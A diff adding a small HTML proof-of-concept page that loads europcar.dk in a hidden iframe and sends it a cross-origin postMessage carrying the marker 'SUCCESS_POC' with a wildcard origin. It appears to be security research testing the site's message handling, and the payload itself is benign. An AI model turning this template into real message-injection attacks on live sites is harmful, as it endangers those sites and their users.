@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html>
+<body>
+
+<iframe id="victim" src="https://www.europcar.dk" style="display:none"></iframe>
+
+<script>
+  document.getElementById("victim").onload = function () {
+    this.contentWindow.postMessage(
+      "SUCCESS_POC",
+      "*"
+    );
+    console.log("postMessage sent");
+  };
+</script>
+
+</body>
+</html>
